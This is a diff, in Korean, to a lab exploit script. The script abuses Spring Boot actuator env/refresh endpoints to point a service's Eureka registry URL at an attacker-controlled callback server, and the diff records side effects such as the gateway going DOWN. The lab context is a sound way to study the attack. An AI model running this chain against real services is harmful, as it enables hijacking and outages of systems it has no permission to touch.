@@ -10,8 +10,11 @@ eureka.client.serviceUrl.defaultZone 주소로 접속한다. 공격자는 이 �
 이 랩에서 확인하는 것:
   - 게이트웨이: env POST 는 405(막혀 있다), refresh 는 200
   - 회원 서비스: env POST 200 → refresh 200 → 공격자 서버로 콜백(레지스트리 조회·등록·하트비트)
-  - 되돌리려고 하면 404: 회원 서비스가 레지스트리를 떠나 게이트웨이 경로가 사라진다.
-    실제 공격자는 되돌리지 않고, 외부에서는 되돌릴 수도 없다. 서비스가 내려간 채로 남는다.
+  - 부수 효과: refresh 만으로 게이트웨이가 Eureka 에 DOWN 으로 등록되어 health 503, readiness 실패가
+    되었다(최종 실행). scripts/reset_gateway.sh 이 재시작으로 복구한다.
+
+되돌리기는 실제 공격자가 하지 않는 랩 운영 조치다. 결과는 타이밍에 달렸다. 회원 서비스가 레지스트리를
+떠난 뒤면 게이트웨이 경로가 사라져 404(검증 실행), 다시 등록된 뒤면 200(최종 실행).
 
 역직렬화 RCE 의 완결 여부는 검증하지 않는다. 이 스크립트가 끝나면 랩을 계속 쓰기 위해
 운영자가 회원 서비스 파드를 재시작해야 한다(scripts/reset_member.sh). 그 전에 서버 로그를
@@ -95,8 +98,8 @@ def main():
     evidence["callbacks"] = list(callbacks)
     L.log(f"콜백 {len(callbacks)}건 수신")
 
-    # 되돌리려 해도 안 된다. 회원 서비스가 레지스트리를 떠나 게이트웨이 경로가 404 이 된다.
-    L.log("--- 되돌리기 시도(게이트웨이 경유) ---")
+    # 되돌리기는 랩 운영 조치다. 회원 서비스가 레지스트리에 아직 없으면 게이트웨이 경로가 404 이 된다.
+    L.log("--- 되돌리기 시도(게이트웨이 경유, 랩 운영 조치) ---")
     evidence["restore_env_status"] = post_env(MEMBER, KEY, ORIGINAL, "restore attempt via gateway")["status"]
     evidence["restore_refresh_status"] = post_refresh(MEMBER, "restore attempt via gateway")["status"]
     server.shutdown()
